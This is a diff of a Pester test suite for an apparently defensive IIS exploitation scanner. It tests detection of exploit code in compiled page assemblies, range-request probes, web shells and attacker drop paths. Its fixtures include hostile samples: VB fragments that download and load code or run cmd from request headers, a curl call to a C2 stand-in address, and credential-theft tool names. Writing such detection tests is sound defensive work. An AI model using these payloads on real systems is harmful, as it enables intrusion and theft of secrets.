@@ -688,8 +688,8 @@ Describe 'Behavioural rules (B3 / NEM-HTTP-*)' {
         function FiredIds($rec) { @((Invoke-NemRules $rec).RuleId) }
     }
 
-    It 'has ten rules, each with valid metadata' {
-        @($NemRules).Count | Should -Be 10
+    It 'has eleven rules, each with valid metadata' {
+        @($NemRules).Count | Should -Be 11
         foreach ($r in $NemRules) {
             $r.Id           | Should -Match '^NEM-HTTP-\d{3}$'
             $r.Severity     | Should -BeIn @('High', 'Medium', 'Info')
@@ -2351,7 +2351,7 @@ Describe '2.4.0 finding NemesIIS evidence: compile cache, 4663, HTTPERR and arch
             @{ Case = 'no line separator'; Text = { $BreakoutVb.Replace($LS, ' ') } }
             @{ Case = 'no curly quote'; Text = { $BreakoutVb.Replace($Q, '"') } }
             @{ Case = 'one repair statement'; Text = { $BreakoutVb.Replace('#If P=0', '').Replace('Sub R(__ctrl)', '').Replace('#Const P=1', '') } }
-            @{ Case = 'no carrier'; Text = { $BreakoutVb.Replace('aspnet_webadmin', 'app') } }
+            @{ Case = 'no carrier'; Text = { $BreakoutVb.Replace('Windows\WinSxS\', 'inetpub\') } }
         ) {
             Test-BreakoutSource ([Text.Encoding]::UTF8.GetBytes((& $Text))) | Should -BeFalse
         }
@@ -3420,7 +3420,7 @@ Describe '2.9.0 source refresh' {
         }
         It 'still needs the repair statements, the carrier page and the line separator: <Case>' -ForEach @(
             @{ Case = 'one repair statement'; Text = { (New-GeneratedVb $SorryCode $Webadmin).Replace('#If n=0', '').Replace('Sub P(__ctrl)', '').Replace('#Const n=1', '') } }
-            @{ Case = 'no carrier page'; Text = { New-GeneratedVb $SorryCode 'amd64_microsoft-windows-app_31bf/x.aspx' } }
+            @{ Case = 'no carrier page'; Text = { (New-GeneratedVb $SorryCode $Webadmin).Replace('Windows/WinSxS/', 'inetpub/') } }   # 2.13.0: any WinSxS page is a carrier
             @{ Case = 'no line separator'; Text = { (New-GeneratedVb $SorryCode $Webadmin).Replace($LS, ' ') } }
             @{ Case = 'no payload'; Text = { (New-GeneratedVb $SorryCode $Webadmin).Replace('Shared Sub New', 'Sub X') } }
         ) {
@@ -4207,7 +4207,8 @@ Describe 'Host signs from first-hand reports read on 15 December 2026' {
         $examples = 'C:\ProgramData\DeviceHealth_0123456789', 'C:\Windows\SystemTemp\nemesis_url', 'C:\Windows\Temp\H_012abc',
             'C:\ProgramData\Microsoft\Windows\Caches\0123456789abcdef0123456789abcdef\pythonw.exe', 'C:\ProgramData\svcd\svcd.exe',
             'C:\ProgramData\windows-check-tools.exe', 'C:\ProgramData\wmca-1a2b3c4d', 'C:\Windows\Microsoft.NET\Framework\v3.5\dllhost.exe',
-            'C:\ProgramData\Microsoft\Windows\fontdrvhost.exe', 'C:\Windows\Temp\nm'
+            'C:\ProgramData\Microsoft\Windows\fontdrvhost.exe', 'C:\Windows\Temp\nm', 'C:\Windows\Temp\nem-rat-staging-0123456789abcdef0123456789abcdef',
+            'C:\Users\Public\Music\AppVShNotify.exe', 'C:\ProgramData\psl.exe', 'C:\ProgramData\mk.stdout'
         foreach ($r in $DropPathRules) {
             $ex = @($examples | Where-Object { $_ -match $r.Rx })
             $ex.Count | Should -BeGreaterThan 0 -Because "the rule $($r.Note) needs an example path here"
@@ -4417,5 +4418,434 @@ Describe 'Release 2.12.0: the Autohunt worm, IIS2Bleed and other first-hand repo
     }
     It 'does not list the legitimate services the worm uses' {
         foreach ($d in 'ipdeny.com', 'www.ipdeny.com', 'api.ipify.org') { $IocDomains | Should -Not -Contain $d }
+    }
+}
+
+Describe 'Release 2.13.0: compiled exploit assemblies, NEMGUARD, IIS2Bleed ranges and other first-hand reports' {
+    BeforeAll {
+        # A stand-in for a compiled page assembly: MZ, padding, type names (ASCII) and a user string (UTF-16). An odd
+        # ASCII length puts the UTF-16 part at an even offset, an even length at an odd one.
+        function New-FakeAssembly([string]$Ascii = '', [string]$Utf16 = '', [int]$Pad = 64, [string]$Magic = 'MZ') {
+            $b = New-Object System.Collections.Generic.List[byte]
+            $b.AddRange([byte[]][Text.Encoding]::ASCII.GetBytes($Magic))
+            $b.AddRange([byte[]](New-Object byte[] $Pad))
+            $b.AddRange([byte[]][Text.Encoding]::ASCII.GetBytes($Ascii)); $b.Add(0)
+            $b.AddRange([byte[]][Text.Encoding]::Unicode.GetBytes($Utf16))
+            $b.AddRange([byte[]](New-Object byte[] 16))
+            , $b.ToArray()
+        }
+        # ReversingLabs: ASP.NET copies the injected code into the compiled class name, punctuation as underscores, before the page path.
+        $script:Carrier = 'windows_winsxs_x86_netfx4_aspnet_webadmin_b03f5f7f11d50a3a_4_0_9600_16384_none_1265bfaabed56d74_default_aspx'
+        function New-ClassName([string]$Code) { "FastObjectFactory_app_web_feb7921b`0__ASP.___1___if_y_0_end_sub_shared_sub_new_$($Code)___end_sub_sub_x___ctrl___const_y_1__endif__lchqvwhg___$Carrier" }
+        $script:LS2 = [string][char]0x2028
+    }
+
+    Context 'exploit code in a compiled page assembly (ReversingLabs, SentinelOne)' {
+        It 'reads the kind of code from the class name: <Kind>' -ForEach @(
+            @{ Kind = 'Sorry ransomware delivery'; Code = 'dim_r_httpcontext_current_request_headers__x_umkbsz___dim_d_new_system_net_webclient___downloaddata_r__system_reflection_assembly_load_d__createinstance__d' }
+            @{ Kind = 'command execution'; Code = 'diagnostics_process_start_new_diagnostics_processstartinfo__cmd__httpcontext_current_request_headers__x_c___with___useshellexecute_false___waitforexit__' }
+            @{ Kind = 'command execution'; Code = 'z_run_httpcontext_current_request__c___0_false_' }
+            @{ Kind = 'command output read-back'; Code = 'r_write_system_io_file_readalltext_system_io_path_gettemppath______o___' }
+            @{ Kind = 'secret or configuration theft'; Code = 'r_headers__x_marker___environment_getenvironmentvariable__aws_region__' }
+            @{ Kind = 'secret or configuration theft'; Code = 'r_write_web_security_machinekey_encode_new_byte___222_173_190_239__2__' }
+            @{ Kind = 'probe'; Code = 'r_headers__x_marker____hackedhacked_' }
+        ) {
+            $r = Get-AssemblyBreakout (New-FakeAssembly -Ascii (New-ClassName $Code))
+            $r.Kind | Should -Be $Kind
+            $r.Form | Should -Be 'class name'
+            $r.Code | Should -BeLike '*shared sub new*'
+            $r.Code | Should -Not -BeLike '*winsxs*'
+            $r.Code | Should -Not -BeLike '*_*'
+            $r.Code.Length | Should -BeLessOrEqual 300
+        }
+        It 'reads the page path the assembly keeps as a user string (<Case>)' -ForEach @(
+            @{ Case = 'plain quote, even offset'; Ascii = 'x'; Quote = '"' }
+            @{ Case = 'plain quote, odd offset'; Ascii = 'xy'; Quote = '"' }
+            @{ Case = 'curly quote'; Ascii = 'x'; Quote = [string][char]0x201D }
+        ) {
+            $path = "/~/:$Quote,1)$LS2#If P=0 Then$LS2End Sub$LS2Shared Sub New$LS2Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo(`"cmd`",HttpContext.Current.Request.Headers(`"X-C`")))"
+            $r = Get-AssemblyBreakout (New-FakeAssembly -Ascii $Ascii -Utf16 $path)
+            $r.Form | Should -Be 'stored page path'
+            $r.Kind | Should -Be 'command execution'
+            $r.Code | Should -BeLike '*Process.Start*'
+        }
+        It 'prefers the class name when both forms are present' {
+            (Get-AssemblyBreakout (New-FakeAssembly -Ascii (New-ClassName 'r_headers__x_marker____hackedhacked_') -Utf16 "/~/:`",1)$LS2#If P=0")).Form | Should -Be 'class name'
+        }
+        It 'leaves alone <Case>' -ForEach @(
+            @{ Case = 'a file without the MZ header'; Make = { New-FakeAssembly -Magic 'ZM' -Ascii (New-ClassName 'z_run_x') } }
+            @{ Case = 'a file of 1 MB or more'; Make = { New-FakeAssembly -Pad 1MB -Ascii (New-ClassName 'z_run_x') } }
+            @{ Case = 'the page path before the code'; Make = { New-FakeAssembly -Ascii "FastObjectFactory_app_web_x`0__ASP.$($Carrier)_end_sub_shared_sub_new_z_run_x" } }
+            @{ Case = 'a class name without the page factory'; Make = { New-FakeAssembly -Ascii ((New-ClassName 'z_run_x').Replace('FastObjectFactory_app_web_', 'Factory_')) } }
+            @{ Case = 'an ordinary page assembly'; Make = { New-FakeAssembly -Ascii "FastObjectFactory_app_web_feb7921b`0__ASP.default_aspx`0System.Web.UI.Page" -Utf16 '~/default.aspx' } }
+            @{ Case = 'a stored path without a line break'; Make = { New-FakeAssembly -Ascii 'x' -Utf16 '/~/:",1) #If P=0' } }
+            @{ Case = 'a line break without the directive closure'; Make = { New-FakeAssembly -Ascii 'x' -Utf16 "Hello$LS2#If P=0" } }
+            @{ Case = 'an empty file'; Make = { [byte[]]@() } }
+        ) {
+            Get-AssemblyBreakout (& $Make) | Should -BeNullOrEmpty
+        }
+        It 'rates compile-cache code by the patch state when it was written: <State>' -ForEach @(
+            @{ State = 'Unpatched'; Patch = { [pscustomobject]@{ Known = $true; Exposed = $true; InstalledOn = $null; ActiveFrom = $null } }; Sev = 'High'; Type = 'PotentialExecutionArtifact'; Conf = 'High'; Note = '*unpatched*' }
+            @{ State = 'Patched'; Patch = { [pscustomobject]@{ Known = $true; Exposed = $false; InstalledOn = [datetime]'2026-12-09'; ActiveFrom = [datetime]'2026-12-09T12:00:00' } }; Sev = 'Medium'; Type = 'ExploitationAttempt'; Conf = 'Moderate'; Note = '*after the fix*' }
+            @{ State = 'Unknown'; Patch = { $null }; Sev = 'Medium'; Type = 'ExploitationAttempt'; Conf = 'Moderate'; Note = '*not known*' }
+        ) {
+            $r = Get-CacheBreakoutRating ([datetime]'2026-12-15T10:00:00') (& $Patch)
+            $r.Severity | Should -Be $Sev
+            $r.EvidenceType | Should -Be $Type
+            $r.Confidence | Should -Be $Conf
+            $r.Note | Should -BeLike $Note
+        }
+        It 'finds the breakout in generated source for another WinSxS page (Lupovis, ReversingLabs)' {
+            $q = [string][char]0x201C
+            $vb = "#ExternalSource(`"C:\Windows\WinSxS\amd64_microsoft-windows-rdweb_31bf\console.aspx`",1)`r`n" +
+                "Dim x = ${q}a${q},1)$LS2#If P=0`r`nEnd Sub`r`nShared Sub New`r`nDim r=HttpContext.Current.Response`r`n" +
+                "r.Headers(${q}X-Other${q})=${q}1${q}`r`nr.End`r`nEnd Sub`r`nSub R(__ctrl)`r`n#Const P=1`r`n#EndIf"
+            Test-BreakoutSource ([Text.Encoding]::UTF8.GetBytes($vb)) | Should -BeTrue
+            Test-BreakoutSource ([Text.Encoding]::UTF8.GetBytes($vb.Replace('Windows\WinSxS\', 'inetpub\'))) | Should -BeFalse
+        }
+    }
+
+    Context 'registry hive copies (SentinelOne, Lupovis)' {
+        It 'recognises a hive by its header and size: <Case>' -ForEach @(
+            @{ Case = 'a hive'; Magic = 'regf'; Size = 8192; Hit = $true }
+            @{ Case = 'too small'; Magic = 'regf'; Size = 4096; Hit = $false }
+            @{ Case = 'another header'; Magic = 'MZxx'; Size = 8192; Hit = $false }
+            @{ Case = 'the header in capitals'; Magic = 'REGF'; Size = 8192; Hit = $false }
+        ) {
+            $p = Join-Path $TestDrive ('h{0}.txt' -f [guid]::NewGuid().ToString('N'))
+            $b = New-Object byte[] $Size; [Text.Encoding]::ASCII.GetBytes($Magic).CopyTo($b, 0)
+            [IO.File]::WriteAllBytes($p, $b)
+            Test-RegistryHiveFile $p | Should -Be $Hit
+        }
+        It 'returns false for a file that is not there' { Test-RegistryHiveFile (Join-Path $TestDrive 'none.hiv') | Should -BeFalse }
+    }
+
+    Context 'NEMGUARD self-check (OffSec, SentinelOne)' {
+        It 'NEM-HTTP-012 fires only for a request from the server itself: <Case>' -ForEach @(
+            @{ Case = 'loopback'; Client = '127.0.0.1'; Server = '10.0.0.5'; Proxy = ''; Ua = 'nemesiis-local-guard/1.0'; Hit = $true }
+            @{ Case = 'IPv6 loopback'; Client = '::1'; Server = '10.0.0.5'; Proxy = ''; Ua = 'nemesiis-local-guard'; Hit = $true }
+            @{ Case = 'its own address'; Client = '10.0.0.5'; Server = '10.0.0.5'; Proxy = ''; Ua = 'nemesiis-local-guard'; Hit = $true }
+            @{ Case = 'another address'; Client = '203.0.113.9'; Server = '10.0.0.5'; Proxy = ''; Ua = 'nemesiis-local-guard'; Hit = $false }
+            @{ Case = 'a client behind a proxy'; Client = '203.0.113.9'; Server = '10.0.0.5'; Proxy = '127.0.0.1'; Ua = 'nemesiis-local-guard'; Hit = $false }
+            @{ Case = 'no address logged'; Client = ''; Server = ''; Proxy = ''; Ua = 'nemesiis-local-guard'; Hit = $false }
+            @{ Case = 'another user agent'; Client = '127.0.0.1'; Server = '10.0.0.5'; Proxy = ''; Ua = 'Mozilla/5.0'; Hit = $false }
+        ) {
+            $rec = [pscustomobject]@{ UriStem = '/'; UriQuery = ''; UserAgent = $Ua; HttpStatus = '200'; ClientIp = $Client; ServerIp = $Server; ProxyIp = $Proxy }
+            (@((Invoke-NemRules $rec).RuleId) -contains 'NEM-HTTP-012') | Should -Be $Hit
+        }
+        It 'reports the self-check in a log as High post-exploitation activity' {
+            $Captured.Clear()
+            $p = Join-Path $TestDrive 'guard.log'
+            Set-Content -LiteralPath $p -Value @('#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query s-port c-ip cs(User-Agent) sc-status sc-substatus sc-win32-status time-taken',
+                '2026-12-16 03:00:00 10.0.0.5 GET / - 80 127.0.0.1 nemesiis-local-guard/1.0 200 0 0 5')
+            Invoke-IisLogScan -Files @(Get-Item -LiteralPath $p) -Since ([datetime]'2026-01-01') -Staged @() | Out-Null
+            $hit = @($Captured | Where-Object RuleId -eq 'NEM-HTTP-012')
+            $hit.Count | Should -Be 1
+            $hit[0].Severity | Should -Be 'High'
+            $hit[0].EvidenceType | Should -Be 'PostExploitationActivity'
+        }
+    }
+
+    Context 'IIS2Bleed range requests (Lupovis, Elastic)' {
+        BeforeAll {
+            $script:RangeHdr = '#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query s-port c-ip cs(User-Agent) cs(Range) sc-status sc-substatus sc-win32-status time-taken'
+            function New-RangeLog([string[]]$Lines, [string]$Hdr = $RangeHdr) {
+                $p = Join-Path $TestDrive ('range{0}.log' -f [guid]::NewGuid().ToString('N'))
+                Set-Content -LiteralPath $p -Value (@($Hdr) + $Lines)
+                Get-Item -LiteralPath $p
+            }
+        }
+        BeforeEach { $Captured.Clear() }
+        It 'reads the sign of <Case>' -ForEach @(
+            @{ Case = 'two open-ended ranges answered 206'; Range = 'bytes=1150-,4096-'; Status = '206'; Ua = 'Mozilla/5.0'; Want = 'two open-ended*' }
+            @{ Case = 'a space logged as +'; Range = 'bytes=1150-,+4096-'; Status = '206'; Ua = ''; Want = 'two open-ended*' }
+            @{ Case = 'a third range'; Range = 'bytes=0-,256-,4096-'; Status = '206'; Ua = ''; Want = 'two open-ended*' }
+            @{ Case = 'the toolkit over-read'; Range = 'bytes=0-15,+999999999-'; Status = '206'; Ua = ''; Want = '*toolkit*' }
+            @{ Case = 'the audit tool'; Range = ''; Status = '200'; Ua = 'iis2bleed-audit/2.0'; Want = '*user agent*' }
+            @{ Case = 'open-ended ranges not answered 206'; Range = 'bytes=1150-,4096-'; Status = '416'; Ua = ''; Want = $null }
+            @{ Case = 'closed ranges'; Range = 'bytes=0-64,1000000000-1000000064'; Status = '206'; Ua = ''; Want = $null }
+            @{ Case = 'one open-ended range'; Range = 'bytes=4096-'; Status = '206'; Ua = ''; Want = $null }
+            @{ Case = 'two closed ranges'; Range = 'bytes=0-15,16-31'; Status = '206'; Ua = ''; Want = $null }
+            @{ Case = 'nothing'; Range = ''; Status = '200'; Ua = 'Mozilla/5.0'; Want = $null }
+        ) {
+            $s = Get-Iis2BleedSign ([pscustomobject]@{ RangeHeader = $Range; HttpStatus = $Status; UserAgent = $Ua })
+            if ($Want) { $s | Should -BeLike $Want } else { $s | Should -BeNullOrEmpty }
+        }
+        It 'reports one row per client and sign under NEM-HTTP-009, and counts no NemesIIS attempt' {
+            $script:LogAttempts = 0; $script:FirstAttemptUtc = $null
+            $f = New-RangeLog @(
+                '2026-12-10 10:00:00 10.0.0.5 GET /iisstart.png - 443 203.0.113.9 Mozilla/5.0 bytes=1150-,4096- 206 0 0 3'
+                '2026-12-10 10:00:01 10.0.0.5 GET /iisstart.png - 443 203.0.113.9 Mozilla/5.0 bytes=1150-,256- 206 0 0 3'
+                '2026-12-10 10:00:02 10.0.0.5 GET /iisstart.png - 443 198.51.100.7 iis2bleed-audit/2.0 - 200 0 0 3')
+            Invoke-IisLogScan -Files @($f) -Since ([datetime]'2026-01-01') -Staged @() | Out-Null
+            $rows = @($Captured | Where-Object { $_.RuleId -eq 'NEM-HTTP-009' -and $_.Severity -eq 'Medium' })
+            $rows.Count | Should -Be 2
+            foreach ($r in $rows) {
+                $r.Check | Should -BeLike 'IIS rule NEM-HTTP-009*'
+                $r.EvidenceType | Should -Be 'ExploitationAttempt'
+                Test-ProbeRow $r | Should -BeFalse
+            }
+            @($rows | Where-Object Detail -like '203.0.113.9*2 request(s)*').Count | Should -Be 1
+            $script:LogAttempts | Should -Be 0
+        }
+        It 'reads the Range value from a custom field that the IIS config names' {
+            $xml = [xml]'<configuration><system.applicationHost><sites><siteDefaults><logFile><customFields>
+                <add logFieldName="RangeHdr" sourceName="Range" sourceType="RequestHeader" />
+                </customFields></logFile></siteDefaults></sites></system.applicationHost></configuration>'
+            $saved = $script:ConfigLogFields
+            try {
+                $script:ConfigLogFields = Get-CustomLogFields $xml
+                $f = New-RangeLog @('2026-12-10 10:00:00 10.0.0.5 GET /iisstart.png - 443 203.0.113.9 - bytes=1150-,4096- 206 0 0 3') ($RangeHdr.Replace('cs(Range)', 'RangeHdr'))
+                Invoke-IisLogScan -Files @($f) -Since ([datetime]'2026-01-01') -Staged @() | Out-Null
+                @($Captured | Where-Object { $_.RuleId -eq 'NEM-HTTP-009' -and $_.Severity -eq 'Medium' }).Count | Should -Be 1
+            } finally { $script:ConfigLogFields = $saved }
+        }
+        It 'reads a bare Range field' {
+            $f = New-RangeLog @('2026-12-10 10:00:00 10.0.0.5 GET /iisstart.png - 443 203.0.113.9 - bytes=1150-,4096- 206 0 0 3') ($RangeHdr.Replace('cs(Range)', 'Range'))
+            Invoke-IisLogScan -Files @($f) -Since ([datetime]'2026-01-01') -Staged @() | Out-Null
+            @($Captured | Where-Object { $_.RuleId -eq 'NEM-HTTP-009' -and $_.Severity -eq 'Medium' }).Count | Should -Be 1
+        }
+        It 'shows the time the server took in the rule detail' {
+            $f = New-RangeLog @('2026-12-10 10:00:00 10.0.0.5 GET /WinSxS/x/default.aspx %23If%20P=0 443 203.0.113.9 - - 200 0 0 1234')
+            Invoke-IisLogScan -Files @($f) -Since ([datetime]'2026-01-01') -Staged @() | Out-Null
+            @($Captured | Where-Object RuleId -eq 'NEM-HTTP-001')[0].Detail | Should -BeLike '* in 1234 ms *'
+        }
+    }
+
+    Context 'log patterns' {
+        It 'reports the request path <Url> (Lupovis): <Hit>' -ForEach @(
+            @{ Url = ' /nms_probe_48213.aspx - '; Hit = $true }
+            @{ Url = ' /nms_scheme_123456.aspx - '; Hit = $true }
+            @{ Url = ' / nms4821 '; Hit = $true }
+            @{ Url = ' /?nms4821 '; Hit = $true }
+            @{ Url = ' /NMSPLANT7f3k2.txt - '; Hit = $true }
+            @{ Url = ' /nms_probe_12.aspx - '; Hit = $false }
+            @{ Url = ' /app/ nms4821 '; Hit = $false }
+            @{ Url = ' / nms48210 '; Hit = $false }
+            @{ Url = ' / id=nms4821 '; Hit = $false }
+        ) {
+            $LogPatterns['Exploit probe path (Lupovis)'].Rx | Should -Not -BeNullOrEmpty
+            $Url -match $LogPatterns['Exploit probe path (Lupovis)'].Rx | Should -Be $Hit
+        }
+        It 'matches the conditional-compile statement in <Url>: <Hit>' -ForEach @(
+            @{ Url = ' /x.aspx p=%23End%20ExternalSource '; Hit = $true }
+            @{ Url = ' /x.aspx p=%23End+ExternalSource '; Hit = $true }
+            @{ Url = ' /x.aspx p=%23EndIf '; Hit = $true }
+            @{ Url = ' /x.aspx p=%23End%20If '; Hit = $true }
+            @{ Url = ' /x.aspx p=%23ExternalSource( '; Hit = $true }
+            @{ Url = ' /x.aspx p=%23Endpoint '; Hit = $false }
+            @{ Url = ' /x.aspx p=%23End '; Hit = $false }
+            @{ Url = ' /page.aspx#Ifrit '; Hit = $false }
+        ) {
+            $Url -match $LogPatterns['VB conditional compile in the URL'].Rx | Should -Be $Hit
+        }
+        It 'reports the shell request <Url> (SentinelOne): <Hit>' -ForEach @(
+            @{ Url = ' /owa/auth/Core_v12.aspx - '; Hit = $true }
+            @{ Url = ' /fm_3fa9c1.aspx - '; Hit = $true }
+            @{ Url = ' /sso-status.aspx - '; Hit = $true }
+            @{ Url = ' /core.aspx - '; Hit = $false }
+            @{ Url = ' /fm_x.aspx - '; Hit = $false }
+        ) {
+            $Url -match $LogPatterns['Reported web shell request (single vendor)'].Rx | Should -Be $Hit
+        }
+        It 'passes the IIS2Bleed lines through the pre-check: <Line>' -ForEach @(
+            @{ Line = '2026-12-10 10:00:00 10.0.0.5 GET /iisstart.png - 443 203.0.113.9 - bytes=1150-,4096- 206 0 0 3' }
+            @{ Line = '2026-12-10 10:00:00 10.0.0.5 GET /iisstart.png - 443 203.0.113.9 iis2bleed-audit/2.0 - 200 0 0 3' }
+        ) {
+            @($PrefilterLineRx | Where-Object { $_.IsMatch($Line) }).Count | Should -BeGreaterThan 0
+        }
+    }
+
+    Context 'host markers and names' {
+        It 'rates the single-vendor command marker in <Text> Medium (from the web process: <Web>)' -ForEach @(
+            @{ Text = 'cmd /c echo ARTEX-AVK-START'; Web = $true; Conf = 'Moderate' }
+            @{ Text = 'certreq.exe -new x NEMB1 header'; Web = $false; Conf = 'Low' }
+            @{ Text = 'powershell -f massdeploy2.ps1 # MASSDEPLOY2'; Web = $false; Conf = 'Low' }
+            @{ Text = 'echo NMSRV12|host|user'; Web = $true; Conf = 'Moderate' }
+            @{ Text = 'curl http://198.51.100.7/c2.ashx?op=getbuild'; Web = $true; Conf = 'Moderate' }
+            @{ Text = 'netsh http add urlacl url=http://+:80/Temporary_Listen_Addresses/ user=Everyone'; Web = $false; Conf = 'Low' }
+        ) {
+            $r = Get-CommandRuleMatch $Text $Web
+            $r.RuleId | Should -Be 'NEM-CMD-001'
+            $r.Severity | Should -Be 'Medium'
+            $r.Confidence | Should -Be $Conf
+            Test-CmdIoc $Text | Should -BeFalse   # one vendor: never in the High list
+        }
+        It 'does not take <Text> for a marker' -ForEach @(
+            @{ Text = 'echo NEMB10' }
+            @{ Text = 'massdeploy.ps1' }
+            @{ Text = 'xartex-avk-1' }
+            @{ Text = 'echo NMSRV1' }
+            @{ Text = 'curl http://x/c2.ashx?op=list' }
+        ) {
+            Get-CommandRuleMatch $Text $true | Should -BeNullOrEmpty
+        }
+        It 'keeps the High marker first when both are there' {
+            (Get-CommandRuleMatch 'echo ARTEX-P5-OK NEMB1' $true).RuleId | Should -Be 'NEM-ARTEX-001'
+        }
+        # Lab: a script block that named a potato tool (a High IoC) and NMSRV12 came out as a High row with the id and the
+        # Low confidence of the Medium rule. The more severe check must name the row.
+        It 'names the row by the rule only when the rule is at least as severe (rule <RuleSev>, other check <Base>)' -ForEach @(
+            @{ RuleSev = 'Medium'; Base = 'High'; Use = $false }
+            @{ RuleSev = 'Medium'; Base = $null; Use = $true }
+            @{ RuleSev = 'Medium'; Base = 'Medium'; Use = $true }
+            @{ RuleSev = 'High'; Base = 'High'; Use = $true }
+            @{ RuleSev = 'High'; Base = 'Medium'; Use = $true }
+        ) {
+            $rule = New-RuleMatch 'NEM-CMD-001' 'test' $RuleSev 'Low' @('nmsrv12')
+            $picked = Select-CommandRule $rule $Base
+            if ($Use) { $picked.RuleId | Should -Be 'NEM-CMD-001' } else { $picked | Should -BeNullOrEmpty }
+        }
+        It 'picks nothing without a rule' { Select-CommandRule $null 'High' | Should -BeNullOrEmpty }
+        It 'uses that choice for process events and script blocks' {
+            ([regex]::Matches($Source, 'Select-CommandRule \$rule ')).Count | Should -Be 2
+            $Source | Should -Not -Match 'Get-HigherSeverity \$\(if \(\$ioc\)'
+        }
+        It 'rates the Temp file <Name> Medium (one vendor)' -ForEach @(
+            @{ Name = 'machinekey-dump.ps1' }, @{ Name = 'machinekey-all.bin' }, @{ Name = 'machinekeys.json' }, @{ Name = 'get-machinekey.exe' }
+            @{ Name = 'york-potato.bin' }, @{ Name = 'SigmaPotato.bin' }, @{ Name = 'deadpotato.bin' }, @{ Name = 'GoEfsPotato-admin.exe' }
+            @{ Name = 'PrintNotifyCustom.cs' }, @{ Name = 'potato-stage.ok' }, @{ Name = 'potato-stage.err' }
+            @{ Name = 'rdweb-clean-observe-0a1b2c3d4e5f-1765900000.txt' }, @{ Name = 'nem-rat-bundle-0123456789abcdef0123456789abcdef.enc' }
+            @{ Name = 'mk.exe' }, @{ Name = 'mk.bat' }, @{ Name = 'mimikatz.exe.b64' }, @{ Name = 'ch.exe' }, @{ Name = 'ar.ps1' }
+            @{ Name = 'mshlpda32.dll' }, @{ Name = 'MicrosoftUpdateDaemon.exe' }, @{ Name = 'sv3a1f.exe' }, @{ Name = 'SvcTelemetry.exe' }, @{ Name = 'SvcTelemetry.dll' }
+            @{ Name = 'PhotoFrame.scr' }, @{ Name = 'wscript-host.cmd' }, @{ Name = 'nmsk7pq2x.txt' }, @{ Name = 'o1234abcd' }, @{ Name = 'o1234abcde' }
+        ) {
+            $Name -match $TempNameMediumRx | Should -BeTrue
+            $Name -match $TempNameRegex | Should -BeFalse
+        }
+        It 'does not rate the Temp file <Name>' -ForEach @(
+            @{ Name = 'mk.exe.config' }, @{ Name = 'machinekey.txt' }, @{ Name = 'sv3a1f9.exe' }, @{ Name = 'o1234abc' }, @{ Name = 'o1234abcdx' }, @{ Name = 'nms12.txt' }
+        ) {
+            $Name -match $TempNameMediumRx | Should -BeFalse
+        }
+        It 'knows the drop path <Path>: <Hit>' -ForEach @(
+            @{ Path = 'C:\Windows\Temp\nem-rat-staging-0123456789abcdef0123456789abcdef'; Hit = $true }
+            @{ Path = 'C:\Windows\Temp\nem-rat-staging-0123456789abcdef0123456789abcdef\hpdiags.exe'; Hit = $true }
+            @{ Path = 'C:\Users\Public\Music\AppVShNotify.exe'; Hit = $true }
+            @{ Path = 'C:\Users\Public\Music\sspicli.dll'; Hit = $true }
+            @{ Path = 'C:\Users\Public\Downloads\JRService.exe'; Hit = $true }
+            @{ Path = 'C:\Users\Public\Downloads\JRTools.dll'; Hit = $true }
+            @{ Path = 'C:\ProgramData\psl.exe'; Hit = $true }
+            @{ Path = 'C:\ProgramData\libpsl-5.dll'; Hit = $true }
+            @{ Path = 'C:\Users\Public\Libraries\runtime.dll'; Hit = $true }
+            @{ Path = 'C:\ProgramData\ag834_chisel.exe'; Hit = $true }
+            @{ Path = 'C:\ProgramData\w\wl.exe'; Hit = $true }
+            @{ Path = 'C:\ProgramData\w\pc_stage.log'; Hit = $true }
+            @{ Path = 'C:\ProgramData\Microsoft\Windows\Caches\WUHealth\layera.ps1'; Hit = $true }
+            @{ Path = 'C:\ProgramData\clever.exe'; Hit = $true }
+            @{ Path = 'C:\ProgramData\mk.stdout'; Hit = $true }
+            @{ Path = 'C:\ProgramData\a.bat'; Hit = $true }
+            @{ Path = 'C:\ProgramData\a.b64'; Hit = $true }
+            @{ Path = 'C:\ProgramData\a.log'; Hit = $false }
+            @{ Path = 'C:\Windows\System32\sspicli.dll'; Hit = $false }
+            @{ Path = 'C:\ProgramData\Vendor\psl.exe'; Hit = $false }
+        ) {
+            $r = Get-DropArtifact $Path
+            [bool]$r | Should -Be $Hit
+            if ($Hit) { $r.Sev | Should -Be 'Medium' }
+        }
+        It 'rates the web-root file name <Name>: <Hit>' -ForEach @(
+            @{ Name = 'iisstart.aspx'; Hit = $true }, @{ Name = 'cache.aspx'; Hit = $true }, @{ Name = 'cache.aspx.bak-nm'; Hit = $true }
+            @{ Name = 'NMSPLANT7f3k2.txt'; Hit = $true }, @{ Name = 's_sam.txt'; Hit = $true }, @{ Name = 's_sec.txt'; Hit = $true }, @{ Name = 's_sys.txt'; Hit = $true }
+            @{ Name = 'iisstart.htm'; Hit = $false }, @{ Name = 'mycache.aspx'; Hit = $false }, @{ Name = 'NMSPLANT.txt'; Hit = $false }, @{ Name = 's_sam.bak'; Hit = $false }
+        ) {
+            $WebFileNameMediumRx | Should -Not -BeNullOrEmpty
+            $Name -match $WebFileNameMediumRx | Should -Be $Hit
+        }
+        It 'knows the shell name <Name> (SentinelOne): <Hit>' -ForEach @(
+            @{ Name = 'Core_v12.aspx'; Hit = $true }, @{ Name = 'fm_3fa9c1.aspx'; Hit = $true }, @{ Name = 'sso-status.aspx'; Hit = $true }
+            @{ Name = 'core.aspx'; Hit = $false }, @{ Name = 'fm_x.aspx'; Hit = $false }, @{ Name = 'sso-status.aspx.cs'; Hit = $false }
+        ) {
+            $Name -match $ReportedShellNameRx | Should -Be $Hit
+        }
+        It 'rates the task <Name> Medium (one vendor)' -ForEach @(@{ Name = '\chp' }, @{ Name = '\upjob' }) {
+            Get-IocTaskSeverity $Name | Should -Be 'Medium'
+        }
+        It 'rates the account <Name> as <Sev>' -ForEach @(
+            @{ Name = 'svc_iis01'; Sev = 'High' }, @{ Name = 'nmsadm'; Sev = 'High' }, @{ Name = 'svc32'; Sev = 'High' }
+            @{ Name = 'WsUsUpd'; Sev = 'Medium' }, @{ Name = 'wsusupd'; Sev = 'Medium' }, @{ Name = 'svcprobe1'; Sev = 'Medium' }
+            @{ Name = 'WsUsUpdate'; Sev = $null }, @{ Name = 'svcprobe12'; Sev = $null }, @{ Name = 'Administrator'; Sev = $null }
+        ) {
+            Get-AttackerAccountSeverity $Name | Should -Be $Sev
+        }
+        It 'recognises a domain administrator group by SID or name: <Sid> <Name> is <Hit>' -ForEach @(
